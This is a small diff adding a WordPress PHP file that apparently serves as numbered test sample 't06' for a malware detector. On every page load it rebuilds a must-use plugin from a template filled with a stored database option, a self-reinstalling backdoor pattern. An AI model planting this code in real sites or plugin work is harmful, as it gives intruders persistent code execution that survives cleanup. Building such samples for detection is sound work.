@@ -1,0 +1,9 @@
+<?php
+// Template read through a plugin constant instead of __DIR__ (Swift's shape), stored fill.
+define('T06_DIR', __DIR__ . '/');
+function t06_heal() {
+    $code = file_get_contents(T06_DIR . 'tpl.php');
+    $code = str_replace('T06_BODY', get_option('t06_cfg'), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t06.php', $code);
+}
+add_action('init', 't06_heal');
